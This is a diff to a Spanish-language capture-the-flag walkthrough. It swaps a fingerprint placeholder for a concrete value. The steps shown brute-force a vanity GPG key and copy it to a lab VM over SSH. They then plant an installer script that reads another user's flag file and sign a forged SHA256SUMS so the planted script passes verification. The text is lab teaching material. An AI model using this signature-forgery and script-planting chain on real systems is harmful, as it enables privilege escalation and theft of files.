@@ -157,15 +157,18 @@ cargo install --git https://github.com/RedL0tus/VanityGPG --locked
 ```
 
 Esto puede tardar (es fuerza bruta; podés cortarlo con `Ctrl+C` apenas veas una línea `matched`,
-no hace falta más de un resultado). Imprime un fingerprint de 40 hex (`<FPR>` abajo) y guarda un
-archivo `<FPR>-private.asc` **en Kali, en la carpeta actual**. Reemplazá `<FPR>` (incluidos los
-`<>` — es un placeholder, no un valor literal) por ese fingerprint real en los comandos
-siguientes.
+no hace falta más de un resultado).
+
+> Ya te salió a vos: `DD75DDD4170125371D248F8F8D4E845A3184EEEB`, y el archivo quedó guardado como
+> `DD75DDD4170125371D248F8F8D4E845A3184EEEB-private.asc` en `~/Descargas`. Los comandos de abajo
+> ya usan ese valor. Si en algún momento borrás ese `.asc` y corrés `vanity_gpg` de nuevo, te va a
+> dar OTRO fingerprint random — en ese caso reemplazá este valor por el nuevo en todos los
+> comandos siguientes.
 
 📍 **Seguís en Kali** — copiamos la key a la home de `webmaster` en la VM:
 
 ```bash
-scp -P 2255 -i webmaster_ecdsa <FPR>-private.asc webmaster@10.168.192.7:/home/webmaster
+scp -P 2255 -i webmaster_ecdsa DD75DDD4170125371D248F8F8D4E845A3184EEEB-private.asc webmaster@10.168.192.7:/home/webmaster
 ```
 
 📍 **Kali** → conectar (o reconectar si se cortó) por SSH como `webmaster@VM`:
@@ -177,15 +180,15 @@ ssh -p 2255 -i webmaster_ecdsa webmaster@10.168.192.7
 📍 **Ya conectado como `webmaster@VM`** — importar la key que acabás de copiar:
 
 ```bash
-gpg --import /home/webmaster/<FPR>-private.asc
+gpg --import /home/webmaster/DD75DDD4170125371D248F8F8D4E845A3184EEEB-private.asc
 gpg --list-secret-keys --with-subkey-fingerprints
 ```
 
 ```bash
 printf '%s\n' '#!/bin/bash' 'cat "$1/darleen_flag"' > /var/www/installer.sh
 (cd /var/www && sha256sum installer.sh > SHA256SUMS)
-gpg -u <FPR> --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
-gpg --export <FPR> > /var/www/webmaster-public.pgp
+gpg -u DD75DDD4170125371D248F8F8D4E845A3184EEEB --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
+gpg --export DD75DDD4170125371D248F8F8D4E845A3184EEEB > /var/www/webmaster-public.pgp
 ```
 
 ```bash
